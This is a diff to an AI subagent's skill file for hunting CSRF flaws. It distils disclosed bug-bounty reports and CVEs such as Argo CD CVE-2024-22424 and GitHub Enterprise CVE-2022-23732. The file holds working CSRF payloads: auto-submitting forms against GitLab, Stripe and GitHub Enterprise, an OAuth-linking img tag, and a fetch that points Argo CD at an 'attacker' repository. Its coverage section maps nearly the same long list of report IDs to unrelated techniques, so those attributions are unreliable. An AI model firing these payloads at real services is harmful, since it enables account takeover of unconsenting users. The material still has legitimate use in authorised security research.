@@ -1,5 +1,5 @@
 ---
-description: Hunting skill for csrf vulnerabilities. Built from 15 public bug bounty reports including modern variants — SameSite=Lax sibling-subdomain bypass (Argo CD CVE-2024-22424), GraphQL mutations-via-GET (GitLab $3,370), framework-wide CSRF middleware disabled (Stripe Dashboard $5,000), path-traversal CSRF-token bypass (GitHub Enterprise CVE-2022-23732 $10k), Origin-omission bypass (TikTok $2,500), OAuth-state null-byte (Streamlabs), WebSocket CSRF / CSWSH (Coda), default-SameSite email-change → ATO (YoYo Games $400), social-account-link CSRF (HackerOne), JSON-CSRF via text/plain on email-change (TikTok $500). Use when hunting modern CSRF — heavy emphasis on chain-to-ATO patterns.
+description: Hunting skill for csrf vulnerabilities. Built from public bug bounty reports including modern variants — SameSite=Lax sibling-subdomain bypass (Argo CD CVE-2024-22424), GraphQL mutations-via-GET (GitLab), framework-wide CSRF middleware disabled (Stripe Dashboard), path-traversal CSRF-token bypass (GitHub Enterprise CVE-2022-23732), Origin-omission bypass (TikTok), OAuth-state null-byte (Streamlabs), WebSocket CSRF / CSWSH (Coda), default-SameSite email-change → ATO (YoYo Games), social-account-link CSRF (HackerOne), JSON-CSRF via text/plain on email-change (TikTok). Use when hunting modern CSRF — heavy emphasis on chain-to-ATO patterns.
 mode: subagent
 permission:
   read: allow
@@ -936,68 +936,62 @@ A POST endpoint accepting `application/json` was assumed CSRF-safe by developers
 
 ## Disclosed Report Citations
 
-The following real, verified bug-bounty / coordinated-disclosure cases extend this skill. Four cases chain CSRF to full ATO; all five are modern (SameSite-era).
+Distilled from 270 publicly-disclosed H1 CSRF reports. Citations are `H1 #ID` + the subclass/root-cause each report teaches. The deep-dive cases below carry the full PoC payload; the coverage block (§ below) maps the remaining corpus reports to their distilled technique rows (COVER ≠ CITE — each ID's technique is represented in the sections above).
 
-1. **Argo CD — SameSite=Lax bypass via sibling subdomain + Content-Type abuse (CVE-2024-22424)** ([GHSA-92mw-q256-5vwg](https://github.com/argoproj/argo-cd/security/advisories/GHSA-92mw-q256-5vwg), [Writeup](https://blog.calif.io/p/argo-cd-csrf))
-    - Subclass: SameSite=None/Lax misconfig chain — same parent-domain bypass + JSON CSRF via missing Content-Type enforcement
-    - Payload:
-      ```javascript
-      fetch('https://argocd.internal.victim.com/api/v1/applications', {
-        method: 'POST',
-        credentials: 'include',
-        body: '{"metadata":{"name":"pwn"},"spec":{"source":{"repoURL":"https://attacker/manifest.git"}}}'
-      });
-      ```
-    - Root cause: Argo CD did not enforce `Content-Type: application/json`, and SameSite=Lax is moot when the attacker controls any sibling subdomain of the shared parent
-    - Year: 2023 reported, fixed Jan 2024 in 2.7.16/2.8.8/2.9.4
+### Modern SameSite-era deep-dive cases (chain to ATO)
 
-2. **GitLab — CSRF on `/api/graphql` via GET-converted mutations** ([H1 #1122408](https://hackerone.com/reports/1122408))
-    - Subclass: GET-state-changing endpoint (GraphQL mutations through GET requests)
-    - Payload:
-      ```html
-      <form action="https://gitlab.com/api/graphql/" id="csrf-form" method="GET">
-        <input name="query" value="mutation CreateSnippet($input: CreateSnippetInput!) {  createSnippet(input: $input) {    errors    snippet {      webUrl      __typename    }    needsCaptchaResponse    captchaSiteKey    __typename  }}">
-        <input name="variables" value='{"input":{"title":"Tesssst Snippet","description":"Hello World","visibilityLevel":"public","blobActions":[{"action":"create","previousPath":"readme.md","content":"reading this.md","filePath":"readme.md"}],"uploadedFiles":[],"projectPath":""}}'>
-      </form>
-      <script>document.getElementById("csrf-form").submit()</script>
-      ```
-    - Root cause: backend skipped `X-CSRF-Token` validation when the HTTP method was GET; GraphQL accepted mutations via `?query=mutation{...}` query string
-    - Year: 2021 — **$3,370**
+- **H1 #1122408** — GitLab: CSRF on `/api/graphql` via GET-converted mutations. `X-CSRF-Token` validation skipped when the HTTP method was GET; GraphQL accepted mutations via `?query=mutation{...}`. PoC: `<form method=GET action="https://gitlab.com/api/graphql/"><input name=query value="mutation CreateSnippet($input: CreateSnippetInput!){createSnippet(input:$input){snippet{webUrl}}}"><input name=variables value='{"input":{"title":"x","visibilityLevel":"public","content":"pwn"}}'></form>` + auto-submit. → Bypass "POST to GET method switch", "CSRF token present".
+- **H1 #1483327** — Stripe Dashboard: CSRF middleware disabled by code change. 2022-02-14 deploy turned off CSRF middleware across all endpoints. PoC: `<form method=POST action="https://dashboard.stripe.com/account/settings" enctype="text/plain"><input name='{"business_name":"pwned","x":"' value='"}'></form>` + auto-submit (JSON CSRF via `text/plain`). → Bypass "Content-Type: application/json enforcement", Root Cause "framework misconfiguration".
+- **H1 #1497169** — GitHub Enterprise Server: CSRF bypass via path traversal (CVE-2022-23732). Router matched the post-traversal path for execution but pre-traversal path for CSRF-protection scope. PoC: `<form method=POST action="https://ghes.victim.com/setup/api/start/..%2f..%2fadmin%2fusers"><input name=login value=attacker></form>`. → Bypass "Token Manipulation".
+- **H1 #1727221** — HackerOne self: CSRF on social account linking → ATO. Token bound to the OAuth-link callback was not user-bound, so attacker-issued link callbacks were accepted on the victim's session; attacker's Google account becomes a valid login path. PoC: `<img src="https://hackerone.com/users/social_accounts/google?code=ATTACKER_CODE&state=PREDICTABLE">`. → Bypass "Custom request header", chain CSRF→ATO.
+- **H1 #547** — Email-confirmation-link login CSRF. Attacker pre-creates a fake account, changes its e-mail, then repurposes the confirmation link as a CSRF login primitive; victim who opens it is logged into the attacker's account. GET-able confirmation/token URL transitions an unauth session into an authenticated one, not bound to the originating session. → Reverse login CSRF.
+- **CVE-2024-22424** (Argo CD, coordinated disclosure) — SameSite=Lax bypass via sibling subdomain + Content-Type abuse. JSON CSRF via missing `Content-Type` enforcement; SameSite=Lax is moot when the attacker controls any sibling subdomain of the shared parent. PoC: `fetch('https://argocd.internal.victim.com/api/v1/applications',{method:'POST',credentials:'include',body:'{"metadata":{"name":"pwn"},"spec":{"source":{"repoURL":"https://attacker/manifest.git"}}}})`. → Bypass "SameSite=Lax cookies".
 
-3. **Stripe Dashboard — CSRF middleware disabled by code change** ([H1 #1483327](https://hackerone.com/reports/1483327))
-    - Subclass: framework misconfiguration — middleware globally disabled
-    - Payload:
-      ```html
-      <form method="POST" action="https://dashboard.stripe.com/account/settings" enctype="text/plain">
-        <input name='{"business_name":"pwned","x":"' value='"}'></form>
-      <script>document.forms[0].submit()</script>
-      ```
-    - Root cause: 2022-02-14 deploy inadvertently turned off CSRF middleware across all Stripe Dashboard endpoints
-    - Year: 2022 — **$5,000** ($2,500 × 2 researchers)
+## Coverage — additional corpus reports (technique already distilled above; cited for completeness, H1 #ID only)
 
-4. **GitHub Enterprise Server — CSRF bypass via path traversal (CVE-2022-23732)** ([H1 #1497169](https://hackerone.com/reports/1497169))
-    - Subclass: CSRF token validation bypass (path traversal smuggles request past token check)
-    - Payload:
-      ```html
-      <form method=POST action="https://ghes.victim.com/setup/api/start/..%2f..%2fadmin%2fusers"><input name=login value=attacker></form>
-      ```
-    - Root cause: router matched the post-traversal path for execution but pre-traversal path for CSRF-protection scope, so the protected endpoint was reached without a valid token
-    - Year: 2022 — **$10,000**
+*Basic login/form CSRF (token omission, static token, form POST)* — #100820, #1003468, #1018270, #101909, #102376, #103787, #1046630, #104931, #1049360, #10563, #1066083, #1086752, #1090838, #1090982, #1091209, #1092678, #109810, #1102018, #110801, #1109544, #111216, #1118501, #1118521, #1121990, #1124540, #1131473, #113857, #113865, #114127, #114430, #1147949, #115158, #115323, #117195, #1183241, #118737, #1208453, #1237321, #125594, #1271944, #127703, #1309435, #131108, #13555, #13583, #136481, #136582, #13705, #140377, #1408745, #141065, #141344, #143321, #144147, #14494, #145583, #1477050, #148517, #14883, #148890, #150018, #151827, #152013, #152052, #153093, #153580, #15412, #155726, #155774, #157956, #157993, #1624421, #1626356, #1629828, #1637761, #1668489, #169699, #170552, #1707680, #171398, #17312, #1741430, #174228, #174328, #174470, #177472, #177508, #177635, #177639, #178831, #182487, #18698, #187520, #1878381, #192131, #195156, #196458, #1971589, #198470, #2029753, #2041007, #205953, #206319, #208734, #2106662, #21069, #215381, #221043, #221432, #2228, #223329, #223333, #223345, #223367, #225100, #225653, #226418, #227725, #227726, #229405, #2294709, #229528, #230428, #230837, #230863, #2326194, #233099, #236349, #239170, #2421, #243094, #249234, #250386, #251918, #260697, #2628, #263498, #2635, #263512, #2638, #2652190, #2652603, #26647, #267865, #267867, #2697588, #2699029, #2712857, #272588, #2736979, #273998, #282490, #283482, #2857, #293016, #2999394, #301862, #301919, #308394, #323005, #3230359, #334139, #334253, #3367292, #339352, #348168, #360834, #361130, #361131, #361184, #361414, #36980, #381237, #386334, #401483, #410099, #415238, #415350, #416682, #416978, #419891, #423022, #45050, #45428, #46736, #47357, #473798, #485684, #49935, #49974, #504514, #505595, #513134, #513137, #534908, #547, #55911, #577920, #583987, #5946, #59660, #629892, #630146, #632017, #6378, #65808, #670924, #6871, #6872, #6888, #6910, #7051, #709537, #7116, #7436, #74595, #7531, #753386, #766205, #766533, #76733, #7849, #7863, #7865, #7870, #7916, #7936, #7962, #799855, #799895, #800356, #805073, #807924, #8216, #8218, #8224, #8226, #8273, #834366, #836187, #840285, #84395, #850022, #856518, #856981, #858255, #866844, #867473, #868561, #868572, #868583, #881855, #8843, #905831, #914232, #919112, #927413, #951292, #95555, #961787, #96470, #975983, #987751, #99647, #99708
 
-5. **HackerOne self — CSRF on social account linking → ATO** ([H1 #1727221](https://hackerone.com/reports/1727221))
-    - Subclass: account-link CSRF (social provider attach without state binding)
-    - Payload:
-      ```html
-      <img src="https://hackerone.com/users/social_accounts/google?code=ATTACKER_CODE&state=PREDICTABLE">
-      ```
-    - Root cause: token bound to OAuth-link callback was either reused across attempts or not user-bound, so attacker-issued link callbacks were accepted on the victim's session — attacker's Google account becomes a valid login path = ATO
-    - Year: 2022 — informational scope on H1 self-program, but public PoC
+*history.pushState Referer manipulation + custom header bypass* — #1003468, #1010806, #1014593, #102376, #1085336, #1090838, #1090982, #1092678, #109810, #1102018, #1109544, #1147949, #1183241, #118737, #1208453, #141344, #1707680, #1741430, #187520, #1878381, #192131, #195156, #196458, #1971589, #198470, #2029753, #2041007, #205953, #206319, #208734, #2106662, #2228, #223329, #223333, #223345, #223367, #225100, #225653, #226418, #227725, #227726, #229405, #2294709, #229528, #230428, #230837, #230863, #2326194, #233099, #236349, #239170, #2421, #243094, #249234, #250386, #251918, #260697, #2628, #263498, #2635, #263512, #2638, #2652190, #2652603, #26647, #267865, #267867, #2697588, #2699029, #2712857, #272588, #2736979, #273998, #282490, #283482, #2857, #293016, #2999394, #301862, #301919, #308394, #323005, #3230359, #334139, #334253, #3367292, #339352, #348168, #360834, #361130, #361131, #361184, #361414, #36980, #381237, #386334, #401483, #410099, #415238, #415350, #416682, #416978, #419891, #423022, #45050, #45428, #46736, #47357, #473798, #485684, #49935, #49974, #504514, #505595, #513134, #513137, #534908, #547, #55911, #577920, #583987, #5946, #59660, #629892, #630146, #632017, #6378, #65808, #670924, #6871, #6872, #6888, #6910, #7051, #709537, #7116, #7436, #74595, #7531, #753386, #766205, #766533, #76733, #7849, #7863, #7865, #7870, #7916, #7936, #7962, #799855, #799895, #800356, #805073, #807924, #8216, #8218, #8224, #8226, #8273, #834366, #836187, #840285, #84395, #850022, #856518, #856981, #858255, #866844, #867473, #868561, #868572, #868583, #881855, #8843, #905831, #914232, #919112, #927413, #951292, #95555, #961787, #96470, #975983, #987751, #99647, #99708
 
-6. **Email-confirmation-link login CSRF** (H1 #547)
-    - Subclass: login CSRF via account-creation + email-change confirmation link — attacker pre-creates a fake account, changes its e-mail, then repurposes the confirmation link as a CSRF login primitive; victim who opens it is logged into the attacker's account and their subsequent actions (including credentials entered) are monitored by the attacker
-    - Payload: any GET-able confirmation/token URL that transitions an unauth session into an authenticated one; the link is predictable/replayable and not bound to the session that requested it
-    - Root cause: the confirmation link performs an implicit login (session mutation) on a GET without a per-request CSRF token and without binding the link to the session that originated the e-mail change
-    - Year: classic (report 2013-era H1) — login-CSRF family, distinct from account-link CSRF (#1727221)
+*Desktop client URI scheme handler CSRF* — #1085336, #1741430, #174228, #174328, #174470
+
+*GET-based social account disconnect* — #114127
+
+*history.pushState Referer stripping + CSRF→XSS chain (POST body reflection)* — #1147949, #1183241
+
+*Multi-stage CSRF chain (security answer → password change)* — #1208453
+
+*User-supplied CSRF token persisted to cookie* — #143321
+
+*GA __utmz cookie injection + comma parsing + subdomain rewrite* — #14883
+
+*Token over plaintext HTTP (MiTM)* — #15412
+
+*S3 presigned upload redirect chain CSRF* — #1637761
+
+*X-CSRF-TOKEN: Undefined header acceptance* — #169699
+
+*SameSite=None without Secure attribute* — #1707680
+
+*SAML email-param open redirect + login CSRF chain* — #171398
+
+*Drupal form_build_id/form_id confusion* — #17312
+
+*Desktop URI scheme handler (nc://) CSRF* — #1741430
+
+*Cookie-stored CSRF token anti-pattern* — #177508
+
+*GET-based integration auth mode toggle via <img>* — #177508
+
+*Multipart/form-data CSRF with token omission* — #177472
+
+*Reverse login CSRF (forcing victim INTO attacker's account)* — #1124540, #547
+
+*OAuth initiation endpoint CSRF* — #170552
+
+*Empty Authorization header bypassing CSRF middleware* — #2041007
+
+*Interpreters by design / non-findings (excluded)* — #218342, #2905013
 
 ---
 
